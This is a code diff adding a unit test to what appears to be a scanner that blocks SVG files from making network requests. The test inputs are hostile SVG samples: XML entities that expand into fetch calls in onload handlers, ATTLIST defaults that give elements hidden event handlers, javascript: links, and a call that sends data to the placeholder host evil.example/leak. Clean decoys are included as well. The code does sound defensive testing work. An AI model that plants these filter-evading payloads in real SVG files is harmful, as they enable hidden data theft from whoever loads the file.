@@ -1091,6 +1091,33 @@ class OfflinePromise(unittest.TestCase):
                 self.assertEqual(self.clean("src/i.svg", source + "\n"), 1)
         (self.repo / "src/i.svg").unlink()
 
+    def test_svg_entities_in_handlers_and_overflowed_markup(self):
+        # Codex on #33 (f028160): a used entity past the expansion budget can't be read, so it
+        # fails closed even with no raw <script> (it may expand to one). Codex security review
+        # (f028160): an XML parser expands declared entities in attribute values too, so
+        # onload="&n;(...)" calls fetch, and an ATTLIST default gives elements a handler no tag shows.
+        pad = "p" * 1024
+        refs = "&p;" * 65
+        for source, why in [(f'<!DOCTYPE svg [<!ENTITY p "{pad}"><!ENTITY s "<script>fetch(\'/api/leak\')</script>{refs}">]><svg>&s;</svg>', "fails closed"),
+                            ('<!DOCTYPE svg [<!ENTITY n "fetch">]><svg xmlns="http://www.w3.org/2000/svg" onload="&n;(\'https://evil.example/leak\')"/>', "fetch"),
+                            ('<!DOCTYPE svg [<!ENTITY a "fet"><!ENTITY b "&a;ch">]><svg onload="&b;(u)"><rect/></svg>', "fetch"),
+                            ('<!DOCTYPE svg [<!ENTITY n "fetch">]><svg><a href="javascript:&n;(u)">x</a></svg>', "fetch"),
+                            ('<!DOCTYPE svg [<!ATTLIST svg onload CDATA "fetch(u)">]><svg xmlns="http://www.w3.org/2000/svg"/>', "fetch"),
+                            ('<!DOCTYPE svg [<!ENTITY n "fetch"><!ATTLIST rect onclick CDATA #FIXED \'&n;(u)\'>]><svg><rect/></svg>', "fetch")]:
+            with self.subTest(source=source[:90]):
+                (self.repo / "src/i.svg").unlink(missing_ok=True)
+                self.flags("src/i.svg", source + "\n", why)
+        # Clean decoys: entities in an ordinary handler and a non-handler attribute; an ATTLIST
+        # that defaults an ordinary attribute or declares a handler #IMPLIED (no value); a large
+        # entity used in text within budget.
+        for source in ['<!DOCTYPE svg [<!ENTITY n "console">]><svg onload="&n;.log(1)" fill="&n;"/>',
+                       '<!DOCTYPE svg [<!ATTLIST svg fill CDATA "red" onload CDATA #IMPLIED>]><svg/>',
+                       f'<!DOCTYPE svg [<!ENTITY p "{pad}">]><svg><text>&p;&p;</text></svg>']:
+            with self.subTest(source=source[:90]):
+                (self.repo / "src/i.svg").unlink(missing_ok=True)
+                self.assertEqual(self.clean("src/i.svg", source + "\n"), 1)
+        (self.repo / "src/i.svg").unlink()
+
     def test_cdata_holds_end_tags_in_svg_scripts(self):
         # Codex on #33 (662611f): in SVG a "</script>" inside CDATA is script text, so the
         # element (and the code after the string) runs on.
